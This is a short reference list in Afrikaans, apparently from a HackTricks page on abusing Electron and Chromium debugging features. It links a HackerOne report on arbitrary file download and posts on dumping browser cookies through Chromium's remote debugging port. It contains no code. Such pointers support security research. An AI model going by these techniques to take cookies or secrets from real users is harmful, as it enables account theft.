+- [7] [Waarom Electron-programme nie jou geheime vertroulik kan stoor nie: --inspect-opsie](https://medium.com/@metnew/why-electron-apps-cant-store-your-secrets-confidentially-inspect-option-a49950d6d51f)
+- [8] [HackerOne-verslag #1274695 - Misbruik van Electron-ontfouting om arbitrêre lêers af te laai](https://hackerone.com/reports/1274695)
+- [9] [Hande in die koekiepot: Stort van koekies met Chromium se afstandontfoutingspoort - SpecterOps](https://posts.specterops.io/hands-in-the-cookie-jar-dumping-cookies-with-chromiums-remote-debugger-port-34c4f468844e)
+- [10] [Ontfouting van mislukkings met koekiestorting met Chromium se afstandontfouter - slyd0g](https://slyd0g.medium.com/debugging-cookie-dumping-failures-with-chromiums-remote-debugger-8a4c4d19429f)
 
 {{#include ../../../banners/hacktricks-training.md}}
